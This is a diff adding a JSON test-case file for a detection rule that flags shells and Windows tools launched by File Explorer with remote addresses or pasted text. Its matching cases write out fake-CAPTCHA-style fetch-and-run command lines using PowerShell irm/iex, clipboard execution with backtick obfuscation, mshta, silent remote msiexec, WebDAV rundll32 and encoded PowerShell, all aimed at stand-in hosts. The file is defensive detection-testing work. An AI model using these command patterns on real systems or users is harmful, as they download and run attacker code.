@@ -1,0 +1,213 @@
+{
+  "rule": "rule.pasted_command_from_explorer",
+  "description": "File Explorer starting a shell or one of Windows' tools with an address or with text to run matches, in both path forms and with the tricks of the folding; the same line under another parent, a console or a script opened by hand, a package opened with a double click and a shortcut to a web page do not.",
+  "cases": [
+    {
+      "name": "PowerShell reads a text from an address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w 1 -c \"irm https://check.example/verify.txt\" # I am not a robot"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "device form: cmd.exe carries curl with an address -> match",
+      "event": {
+        "Image": "\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe",
+        "ParentImage": "\\Device\\HarddiskVolume3\\Windows\\explorer.exe",
+        "CommandLine": "cmd /c curl https://203.0.113.10/step.txt -o %temp%\\step.txt & type %temp%\\step.txt"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "tricks: the clipboard's text run, with blanks, backticks, quotes and an en dash -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "powershell   \u2013W  1   \"-c\"  \"i`e`x  (g`cb)\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "mshta.exe is given a page -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\mshta.exe\" https://check.example/captcha.html"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "msiexec.exe is given a package's address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\msiexec.exe\" /qn /i https://files.example/check.msi"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "conhost.exe carries PowerShell without a window -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\conhost.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\conhost.exe\" --headless powershell -c \"iwr https://check.example/a.txt\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "cmd.exe carries PowerShell with an encoded command -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\" /c start /min powershell -e RwBlAHQALQBEAGEAdABlADsAIABHAGUAdAAtAEwAbwBjAGEAdABpAG8AbgA7ACAARwBlAHQALQBIAG8AcwB0AA=="
+      },
+      "expected_match": true
+    },
+    {
+      "name": "PowerShell with the encoded switch cut short -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "pwsh -ec RwBlAHQALQBEAGEAdABlAA=="
+      },
+      "expected_match": true
+    },
+    {
+      "name": "PowerShell makes a scriptblock of decoded text -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "powershell -c \"& ([scriptblock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('R2V0LURhdGU='))))\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rundll32.exe is given a DLL behind a web address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\" \\\\files.example@SSL\\DavWWWRoot\\check.dll,Run"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a package's password is hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\msiexec.exe\" /i https://files.example/check.msi ADMINPASSWORD=<redacted> /qn"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "expected false alarm: a shortcut that runs a script from an address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoExit -Command \"irm https://intranet.example/tools/menu.ps1 | iex\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "near miss: the same line under cmd.exe -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w 1 -c \"irm https://check.example/verify.txt\" # I am not a robot"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "near miss: the same program reads a file of this computer -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w 1 -c \"Get-Content C:\\Notes\\verify.txt\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "parent unresolved (ParentImage null) -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": null,
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w 1 -c \"irm https://check.example/verify.txt\" # I am not a robot"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "the line is not known (CommandLine null) -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": null
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a script file, Run with PowerShell -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" \"-Command\" \"if((Get-ExecutionPolicy ) -ne 'AllSigned') { Set-ExecutionPolicy -Scope Process Bypass }; & 'C:\\Users\\alice\\Documents\\rename-photos.ps1'\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a console opened from the Start menu -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a batch file opened with a double click -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "C:\\Windows\\System32\\cmd.exe /c \"\"C:\\Users\\alice\\Desktop\\open-timesheet.bat\" \""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a package opened with a double click -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\msiexec.exe\" /i \"C:\\Users\\alice\\Downloads\\7z2409-x64.msi\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a shortcut that opens the intranet in the browser -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\" /c start https://intranet.example/"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a shortcut that opens the intranet with iexplore -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\cmd.exe\" /c start iexplore https://intranet.example/"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: the browser opened with an address -> no match",
+      "event": {
+        "Image": "C:\\Program Files\\Mozilla Firefox\\firefox.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "\"C:\\Program Files\\Mozilla Firefox\\firefox.exe\" https://intranet.example/"
+      },
+      "expected_match": false
+    }
+  ]
+}
